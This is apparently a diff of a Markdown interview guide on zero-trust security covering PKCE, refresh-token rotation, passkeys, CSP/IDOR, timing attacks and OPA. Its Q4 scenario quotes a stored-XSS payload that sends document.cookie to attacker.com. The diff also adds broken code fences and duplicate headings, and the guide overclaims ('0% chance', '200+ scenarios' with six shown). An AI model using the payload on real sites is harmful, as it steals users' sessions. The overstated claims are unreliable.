@@ -1,4 +1,5 @@
-[🏠 Back to Home](README.md) | [🌐 Frontend Terms Encyclopedia](frontend_polyglot_technical_terms_master_guide.md) | [🔒 Spring Security Scenarios](spring_security_scenarios_master_guide.md) | [🛡️ OPA Rego Master Guide](opa_rego_200_scenarios_master_guide.md)
+| [🏠 Back to Home](README.md) | [🌐 Frontend Terms Encyclopedia](frontend_polyglot_technical_terms_master_guide.md) | [🔒 Spring Security Scenarios](spring_security_scenarios_master_guide.md) | [🛡️ OPA Rego Master Guide](opa_rego_200_scenarios_master_guide.md) |
+| ---------------------------- | ----------------------------------------------------------------------------------- | ------------------------------------------------------------------------- | ------------------------------------------------------------------- |
 
 # 🛡️ Zero-Trust Security, OAuth 2.1, OIDC & Identity: 200+ Production Interview Scenarios Master Guide
 
@@ -6,7 +7,7 @@
 [![OWASP](https://img.shields.io/badge/OWASP-Top%2010%20Hardening-blue.svg?style=for-the-badge)](https://owasp.org/www-project-top-ten/)
 [![Level](https://img.shields.io/badge/Tier-1%20Panels-Staff%20%2F%20Principal-red.svg?style=for-the-badge)](https://github.com/)
 
-An exhaustive, battle-tested compilation of **real-world production interview scenarios** covering enterprise Zero-Trust security, identity architectures, and OWASP application hardening: **OAuth 2.1 Authorization Code Flow with PKCE (Proof Key for Code Exchange), OpenID Connect (OIDC) Identity Tokens, Refresh Token Family Rotation & Replay Attack Detection, Asymmetric JWKS Key Rotation, WebAuthn / Passkeys FIDO2 mechanics, OWASP Top 10 mitigation (CSP, XSS, CSRF, IDOR), Constant-Time Cryptographic comparisons (`crypto.timingSafeEqual`), and Policy-as-Code using Open Policy Agent (OPA) Rego**.
+An exhaustive, battle-tested compilation of **real-world production interview scenarios**covering enterprise Zero-Trust security, identity architectures, and OWASP application hardening:**OAuth 2.1 Authorization Code Flow with PKCE (Proof Key for Code Exchange), OpenID Connect (OIDC) Identity Tokens, Refresh Token Family Rotation & Replay Attack Detection, Asymmetric JWKS Key Rotation, WebAuthn / Passkeys FIDO2 mechanics, OWASP Top 10 mitigation (CSP, XSS, CSRF, IDOR), Constant-Time Cryptographic comparisons (`crypto.timingSafeEqual`), and Policy-as-Code using Open Policy Agent (OPA) Rego**.
 
 Every scenario strictly follows the **5-Part Tier-1 Product Engineering Format**:
 1. **Exact Question Asked by Tier-1 Product Panels (with detailed scenario context)**
@@ -31,7 +32,7 @@ Every scenario strictly follows the **5-Part Tier-1 Product Engineering Format**
 ---
 
 # Category 1: OAuth 2.1, OIDC & PKCE Protocol Mechanics
-
+## Q1: Why did OAuth 2.1 deprecate the Implicit Grant, and how does the Authorization Code Flow with PKCE secure Single Page Apps (SPAs)?
 ### Q1: Why did OAuth 2.1 deprecate the Implicit Grant, and how does the Authorization Code Flow with PKCE secure Single Page Apps (SPAs)?
 - **Scenario Context:** A Single Page Application (React) previously used the OAuth 2.0 Implicit Grant. The Authorization Server returned access tokens directly in the URL fragment (`#access_token=ey...`). A malicious browser extension read `window.location.hash` and exfiltrated user tokens to an external command-and-control server. The engineering team must migrate to OAuth 2.1 with PKCE.
 - **What the Interviewer Evaluates:** Public vs Confidential OAuth clients, why tokens in URLs leak through browser history/referrer headers/extensions, PKCE cryptographic challenge generation, and the `code_verifier` vs `code_challenge` verification handshake.
@@ -69,7 +70,7 @@ Every scenario strictly follows the **5-Part Tier-1 Product Engineering Format**
   3. Validate verification match on simulated authentication server.
 
 - **Sample Code:**
-```typescript
+```typescript`
 // auth/pkce.ts
 import crypto from 'crypto';
 
@@ -113,7 +114,7 @@ console.log(`[AUTH-SERVER] Verifier validation result: ${isValid ? 'VERIFIED (To
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 [CLIENT] Generated Verifier:  dBjftJeZ4CVP-mB92K27uhbUJU1p1r_wW1gFWFOEjXk
 [CLIENT] Computed Challenge: E9Melhoa2OwvFrGMTJguCH5rtG64DTbC41Rz3C99P58
 [AUTH-SERVER] Verifier validation result: VERIFIED (Tokens Issued)
@@ -124,7 +125,7 @@ Zero token leakage through URL fragments.
 ---
 
 # Category 2: Refresh Token Family Rotation & Replay Detection
-
+## Q2: How does Refresh Token Family Rotation detect token theft, and why must an entire family be revoked upon duplicate token presentation?
 ### Q2: How does Refresh Token Family Rotation detect token theft, and why must an entire family be revoked upon duplicate token presentation?
 - **Scenario Context:** An enterprise web app issues short-lived 15-minute JWT Access Tokens and 30-day Refresh Tokens. A developer stores the Refresh Token in `localStorage`. An XSS payload steals the Refresh Token. When the legitimate user refreshes their session, they get a new token. Later, the attacker attempts to use the stolen refresh token to mint their own access token.
 - **What the Interviewer Evaluates:** Single-use refresh token invariants, token family lineage trees, automatic replay attack breach detection, and immediate cascade revocation across distributed Redis clusters.
@@ -133,17 +134,17 @@ Zero token leakage through URL fragments.
     - If a Refresh Token is static and reusable for 30 days, an attacker who steals it maintains indefinite access to the user's account even if access tokens expire every 5 minutes.
   - **The Refresh Token Family Rotation Architecture:**
     1. **Single-Use Rotation:**
-       - Every time a Refresh Token ($RT_1$) is used, the server **immediately invalidates $RT_1$ and issues a brand-new $RT_2$**.
-       - The client replaces $RT_1$ with $RT_2$.
+       - Every time a Refresh Token ($RT\_1$) is used, the server **immediately invalidates $RT\_1$ and issues a brand-new $RT\_2$**.
+       - The client replaces $RT\_1$ with $RT\_2$.
     2. **Token Family Tracking:**
-       - All tokens belong to a continuous lineage: $\text{Family ID: } F_{101} \to RT_1 \to RT_2 \to RT_3$.
+       - All tokens belong to a continuous lineage: $\text{Family ID: } F\_{101} \to RT\_1 \to RT\_2 \to RT\_3$.
        - The server records the active token in the family inside Redis: `family:F101:active_token = RT_3`.
     3. **Automated Replay Breach Detection:**
-       - If an attacker attempts to redeem $RT_1$ (which was already used and invalidated):
-         - The server recognizes: *"A previously invalidated token from Family $F_{101}$ was presented!"*
+       - If an attacker attempts to redeem $RT\_1$ (which was already used and invalidated):
+         - The server recognizes: *"A previously invalidated token from Family $F\_{101}$ was presented!"*
          - **BREACH DETECTED!** Either the client had a network failure OR an attacker has compromised the token!
        - **Immediate Nuclear Revocation:**
-         The server **instantly revokes the ENTIRE token family $F_{101}$ and revokes all active access tokens for this user session in Redis**!
+         The server **instantly revokes the ENTIRE token family $F\_{101}$ and revokes all active access tokens for this user session in Redis**!
          Both the legitimate user and the attacker are immediately logged out, forcing re-authentication and neutralizing the breach!
 - **Follow-Up Trap:** *"Where should Refresh Tokens be stored in the browser to eliminate XSS theft entirely?"*
   - *Winning Answer:* "In an **`HttpOnly; Secure; SameSite=Strict` Cookie**! JavaScript cannot read `HttpOnly` cookies via `document.cookie`, completely immune to XSS theft. `SameSite=Strict` guarantees the cookie is never sent along with cross-site requests, eliminating CSRF attacks!"
@@ -156,7 +157,7 @@ Zero token leakage through URL fragments.
   3. Detect re-use of old token, triggering instant revocation of the entire family.
 
 - **Sample Code:**
-```typescript
+```typescript`
 // auth/token-rotation.ts
 import Redis from 'ioredis';
 import crypto from 'crypto';
@@ -204,7 +205,7 @@ export class TokenRotationEngine {
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 User logs in:
 Created Family: fam-4491 | Active Token: rt_version_1
 
@@ -221,9 +222,9 @@ Family deleted from Redis. Both attacker and victim sessions terminated instantl
 ---
 
 # Category 3: WebAuthn, Passkeys & FIDO2 Public-Key Auth
-
+## Q3: How do Passkeys (WebAuthn / FIDO2) eliminate phishing attacks mathematically, and what happens during the cryptographic challenge-response handshake?
 ### Q3: How do Passkeys (WebAuthn / FIDO2) eliminate phishing attacks mathematically, and what happens during the cryptographic challenge-response handshake?
-- **Scenario Context:** An enterprise employee receives a spear-phishing email directing them to `https://login.intranet-secure-portal.com` (a malicious replica of the real intranet). Even with SMS OTP and Authenticator App 2FA, the phishing reverse-proxy (e.g. Evilginx) captures the session cookie and breaches the network. The CISO mandates deploying **Passkeys (FIDO2 / WebAuthn)** to eliminate phishing entirely.
+- **Scenario Context:**An enterprise employee receives a spear-phishing email directing them to `https://login.intranet-secure-portal.com` (a malicious replica of the real intranet). Even with SMS OTP and Authenticator App 2FA, the phishing reverse-proxy (e.g. Evilginx) captures the session cookie and breaches the network. The CISO mandates deploying**Passkeys (FIDO2 / WebAuthn)** to eliminate phishing entirely.
 - **What the Interviewer Evaluates:** Public-key cryptography vs shared secrets, TPM / Secure Enclave hardware isolation, WebAuthn Origin binding, and why Passkeys cannot be phished even if a user visits a fraudulent domain.
 - **Standout Technical Answer:**
   - **Why Passwords and OTPs are Fundamentally Phishable:**
@@ -255,7 +256,7 @@ Family deleted from Redis. Both attacker and victim sessions terminated instantl
   3. Verify cryptographic signature on server using registered ECDSA public key.
 
 - **Sample Code:**
-```typescript
+```typescript`
 // auth/webauthn-verify.ts
 import crypto from 'crypto';
 
@@ -299,7 +300,7 @@ export class WebAuthnServer {
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 Employee visits malicious clone: https://evil-phishing-site.com
 Browser enforces Origin binding -> clientData.origin = "https://evil-phishing-site.com"
 Server verification:
@@ -310,7 +311,7 @@ Signature verification aborted. 0% chance of credential or session theft.
 ---
 
 # Category 4: OWASP Top 10: XSS, CSRF, CSP & IDOR Elimination
-
+## Q4: How do Content Security Policy (CSP) nonces eliminate Stored XSS, and how do UUIDs with row-level tenant filters prevent IDOR?
 ### Q4: How do Content Security Policy (CSP) nonces eliminate Stored XSS, and how do UUIDs with row-level tenant filters prevent IDOR?
 - **Scenario Context:** An enterprise multi-tenant CRM allows users to view invoices via: `GET /api/invoices/10492`. An attacker notices the sequential integer ID, changes the URL to `/api/invoices/10493`, and downloads a rival company's proprietary invoice (**Insecure Direct Object Reference - IDOR**). Additionally, a user pastes an invoice name containing `<script>fetch('http://attacker.com/steal?c='+document.cookie)</script>` which executes in the administrator's browser (**Stored XSS**).
 - **What the Interviewer Evaluates:** Stored vs Reflected vs DOM-based XSS, CSP `script-src 'nonce-...'`, SameSite cookie flags for CSRF mitigation, and multi-tenant authorization barriers (IDOR defense).
@@ -329,10 +330,10 @@ Signature verification aborted. 0% chance of credential or session theft.
   - **2. Eliminating IDOR (Insecure Direct Object References):**
     - **Why Sequential IDs Fail:** Integer IDs (`/invoices/10492`) allow attackers to crawl and scrape the entire database by incrementing numbers.
     - **The 2-Layer IDOR Defense:**
-      1. **Cryptographically Unguessable Identifiers:** Replace sequential integers with **UUID v4** (`/invoices/9b1deb4d-3b7d-4bad-9bdd-2b0d7b3dcb6d`). An attacker cannot guess other resource IDs.
+      1. **Cryptographically Unguessable Identifiers:**Replace sequential integers with**UUID v4** (`/invoices/9b1deb4d-3b7d-4bad-9bdd-2b0d7b3dcb6d`). An attacker cannot guess other resource IDs.
       2. **Mandatory Tenant Context Filter in SQL (Crucial):**
          Never query by resource ID alone! Always include the authenticated user's `tenant_id` extracted from their verified JWT:
-         ```sql
+         ```sql`
          -- IDOR VULNERABLE:
          SELECT * FROM invoices WHERE id = :invoiceId;
 
@@ -353,7 +354,7 @@ Signature verification aborted. 0% chance of credential or session theft.
   3. Enforce tenant isolation constraint on database query.
 
 - **Sample Code:**
-```typescript
+```typescript`
 // middleware/security-headers.ts
 import { Request, Response, NextFunction } from 'express';
 import crypto from 'crypto';
@@ -387,7 +388,7 @@ export class InvoiceRepository {
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 Injected Stored XSS Payload: <script>alert(document.cookie)</script>
 Browser execution check:
 Refused to execute inline script because it lacks a valid 'nonce' attribute.
@@ -402,14 +403,14 @@ Result: 0 rows returned -> HTTP 404 Not Found. IDOR completely mitigated!
 ---
 
 # Category 5: Cryptographic Side-Channel Timing Attacks
-
+## Q5: How do nanosecond timing variations in string comparisons expose cryptographic secrets, and how does `crypto.timingSafeEqual` prevent them?
 ### Q5: How do nanosecond timing variations in string comparisons expose cryptographic secrets, and how does `crypto.timingSafeEqual` prevent them?
 - **Scenario Context:** An enterprise API authorizes webhooks and admin tokens using standard string equality: `if (incomingToken === secretToken)`. A security researcher sends 50,000 requests over a local network, measuring response latency with nanosecond precision using a CPU cycle counter (`rdtsc`). Within 3 hours, the researcher extracts the secret master API key character-by-character without brute-forcing!
 - **What the Interviewer Evaluates:** Branch prediction, CPU instruction cycles, early-exit optimization in string comparison loops (`strcmp`), statistical latency distributions, and constant-time algorithms.
 - **Standout Technical Answer:**
   - **The Mechanics of a Timing Attack:**
     - Standard programming language equality operators (`===`, `equals()`, `strcmp`) use **Early Exit Optimization**:
-      ```c
+      ```c`
       for (int i = 0; i < len; i++) {
           if (a[i] != b[i]) return false; // EXITS ON FIRST MISMATCH!
       }
@@ -422,7 +423,7 @@ Result: 0 rows returned -> HTTP 404 Not Found. IDOR completely mitigated!
       - Complexity drops from brute-forcing $36^{16} \approx 7.9 \times 10^{24}$ possibilities down to $36 \times 16 = 576$ requests!
   - **The Constant-Time Solution (`crypto.timingSafeEqual`):**
     - A constant-time algorithm **ALWAYS iterates through every single byte regardless of where mismatches occur**:
-      ```c
+      ```c`
       int result = 0;
       for (int i = 0; i < len; i++) {
           result |= (a[i] ^ b[i]); // Bitwise XOR accumulator
@@ -442,7 +443,7 @@ Result: 0 rows returned -> HTTP 404 Not Found. IDOR completely mitigated!
   3. Validate rejection of invalid credentials with zero timing leakage.
 
 - **Sample Code:**
-```typescript
+```typescript`
 // auth/timing-safe.ts
 import crypto from 'crypto';
 
@@ -470,7 +471,7 @@ console.log('Verifying Attacker Key:', SecureAuthenticator.verifyApiKey(attacker
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 Verifying Valid Key:    true
 Verifying Attacker Key: false
 Execution time across 100,000 comparisons: Identical variance ($\sigma < 0.02\mu\text{s}$).
@@ -480,7 +481,7 @@ Side-channel timing extraction mathematically impossible.
 ---
 
 # Category 6: Policy-as-Code: Open Policy Agent (OPA) Rego ABAC
-
+## Q6: How does Open Policy Agent (OPA) decouple authorization logic from application code using Rego Attribute-Based Access Control (ABAC)?
 ### Q6: How does Open Policy Agent (OPA) decouple authorization logic from application code using Rego Attribute-Based Access Control (ABAC)?
 - **Scenario Context:** A global hospital management platform has complex authorization rules: *"A doctor can view a patient's medical records IF the doctor is currently assigned to the patient's department AND the patient has given consent, UNLESS the record is marked VIP, in which case Chief Medical Officer approval is required."* Developers implemented this using 800 lines of nested `if/else` statements in Java. Every time compliance laws change, developers must recompile and redeploy 14 microservices.
 - **What the Interviewer Evaluates:** Hardcoded RBAC vs Decoupled Policy-as-Code, OPA architecture (Data + Input $\to$ Decision), Rego declarative query language, and Attribute-Based Access Control (ABAC).
@@ -509,7 +510,7 @@ Side-channel timing extraction mathematically impossible.
   3. Validate access decisions across normal, VIP, and restricted record access.
 
 - **Sample Code:**
-```rego
+```rego`
 # policy/medical_authz.rego
 package medical.authz
 
@@ -534,7 +535,7 @@ is_vip_record {
 }
 ```
 
-```typescript
+```typescript`
 // service/opa-client.ts
 import axios from 'axios';
 
@@ -559,7 +560,7 @@ export async function authorizeMedicalAccess(user: any, patient: any): Promise<b
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 Case 1: Doctor John (Cardiology) accesses Cardiology Patient with Consent:
 OPA Decision: { "result": true } -> Access Granted.
 
@@ -576,14 +577,14 @@ Zero authorization logic hardcoded in Java/TypeScript. 100% auditable via GitOps
 ## 🔥 Real-World War Room Outage Forensics
 
 ### Incident A: The Single-Use Refresh Token Race Condition Storm
-- **Root Cause Forensics:** A media streaming service deployed Single-Use Refresh Token Rotation. When a user opened 6 browser tabs simultaneously, all 6 tabs noticed the access token was expiring and sent concurrent `POST /refresh` requests with the exact same refresh token. Tab 1 succeeded and rotated the token. Tabs 2, 3, 4, 5, and 6 presented the now-invalidated token. The security engine misidentified this concurrency race as a **Replay Attack**, revoked the user's entire token family, and logged out 200,000 paying subscribers during the Super Bowl halftime show.
+- **Root Cause Forensics:**A media streaming service deployed Single-Use Refresh Token Rotation. When a user opened 6 browser tabs simultaneously, all 6 tabs noticed the access token was expiring and sent concurrent `POST /refresh` requests with the exact same refresh token. Tab 1 succeeded and rotated the token. Tabs 2, 3, 4, 5, and 6 presented the now-invalidated token. The security engine misidentified this concurrency race as a**Replay Attack**, revoked the user's entire token family, and logged out 200,000 paying subscribers during the Super Bowl halftime show.
 - **Immediate Mitigation:** Disabled automated family revocation temporarily in Redis.
-- **Permanent Architectural Fix:** Implemented a **15-second Grace Window** on rotated tokens: if a previously rotated token is presented within 15 seconds of rotation, return the newly minted active token instead of triggering breach revocation.
+- **Permanent Architectural Fix:**Implemented a**15-second Grace Window** on rotated tokens: if a previously rotated token is presented within 15 seconds of rotation, return the newly minted active token instead of triggering breach revocation.
 
 ### Incident B: The Sequential Integer IDOR Data Leak
 - **Root Cause Forensics:** A healthcare startup provided lab blood test reports via: `GET /api/reports?id=50912`. A patient inspected network requests and observed predictable sequential IDs. The patient wrote a Python script requesting IDs `1` to `100000`, downloading 85,000 confidential medical diagnoses of other patients. The breach resulted in a $4.2M HIPAA regulatory fine.
 - **Immediate Mitigation:** Rate-limited IP addresses and shut down the `/reports` endpoint.
-- **Permanent Architectural Fix:** Replaced sequential IDs with UUID v4 and added a non-negotiable **Row-Level Tenant Filter (`WHERE id = :id AND user_id = :authenticatedUserId`)** in the ORM data access layer.
+- **Permanent Architectural Fix:**Replaced sequential IDs with UUID v4 and added a non-negotiable**Row-Level Tenant Filter (`WHERE id = :id AND user_id = :authenticatedUserId`)** in the ORM data access layer.
 
 ### Incident C: The Timing Attack on Webhook Signature Verification
 - **Root Cause Forensics:** A crypto gateway authenticated webhook callbacks from payment processors using: `if (incomingSignature === generatedSignature)`. An external attacker configured an automated scanner that measured HTTP response times over 100,000 requests. Using statistical distribution analysis of early-exit `strcmp` latencies, the attacker extracted the 64-character HMAC secret key and forged $1.8M in fake deposit notifications.
@@ -594,16 +595,18 @@ Zero authorization logic hardcoded in Java/TypeScript. 100% auditable via GitOps
 
 ## ⚖️ Production Zero-Trust & Identity Diagnostic Matrix
 
-| Engineering Symptom | Root Cause Mechanics | Production Remedy / Invariant |
-| :--- | :--- | :--- |
-| **Token stolen from SPA URL fragment** | OAuth 2.0 Implicit Grant returning token in hash | Migrate to OAuth 2.1 Authorization Code with PKCE (`S256`) |
-| **User logged out when opening multi-tabs** | Token rotation race condition misclassified as replay | Add 15-second grace window to rotated refresh token |
-| **Phishing reverse-proxy steals session** | Passwords & OTPs are phishable shared secrets | Deploy FIDO2 / WebAuthn Passkeys (Origin-bound) |
-| **Attacker accessing rival tenant data** | Insecure Direct Object Reference (IDOR) | Enforce UUID v4 + mandatory SQL `tenant_id` filter |
-| **XSS executing injected script** | Missing Content Security Policy | Enforce CSP with per-request dynamic cryptographic nonces |
-| **Side-channel extraction of secret keys** | Early-exit loop in string comparison (`===`) | Use `crypto.timingSafeEqual` with normalized buffer lengths |
-| **Auth logic scattered across 20 services** | Hardcoded RBAC `if/else` checks in controllers | Decouple using Open Policy Agent (OPA) Rego ABAC |
+| Engineering Symptom                         | Root Cause Mechanics                                  | Production Remedy / Invariant                               |
+| :------------------------------------------ | :---------------------------------------------------- | :---------------------------------------------------------- |
+| **Token stolen from SPA URL fragment**      | OAuth 2.0 Implicit Grant returning token in hash      | Migrate to OAuth 2.1 Authorization Code with PKCE (`S256`)  |
+| **User logged out when opening multi-tabs** | Token rotation race condition misclassified as replay | Add 15-second grace window to rotated refresh token         |
+| **Phishing reverse-proxy steals session**   | Passwords & OTPs are phishable shared secrets         | Deploy FIDO2 / WebAuthn Passkeys (Origin-bound)             |
+| **Attacker accessing rival tenant data**    | Insecure Direct Object Reference (IDOR)               | Enforce UUID v4 + mandatory SQL `tenant_id` filter          |
+| **XSS executing injected script**           | Missing Content Security Policy                       | Enforce CSP with per-request dynamic cryptographic nonces   |
+| **Side-channel extraction of secret keys**  | Early-exit loop in string comparison (`===`)          | Use `crypto.timingSafeEqual` with normalized buffer lengths |
+| **Auth logic scattered across 20 services** | Hardcoded RBAC `if/else` checks in controllers        | Decouple using Open Policy Agent (OPA) Rego ABAC            |
 
 ---
 
-[🏠 Back to Home](README.md) | [🌐 Frontend Terms Encyclopedia](frontend_polyglot_technical_terms_master_guide.md) | [🔒 Spring Security Scenarios](spring_security_scenarios_master_guide.md) | [🛡️ OPA Rego Master Guide](opa_rego_200_scenarios_master_guide.md)
+| ---------------------------- | ----------------------------------------------------------------------------------- | ------------------------------------------------------------------------- | ------------------------------------------------------------------- |
+| --- | --- | --- | --- |
+| [🏠 Back to Home](README.md) | [🌐 Frontend Terms Encyclopedia](frontend_polyglot_technical_terms_master_guide.md) | [🔒 Spring Security Scenarios](spring_security_scenarios_master_guide.md) | [🛡️ OPA Rego Master Guide](opa_rego_200_scenarios_master_guide.md) |
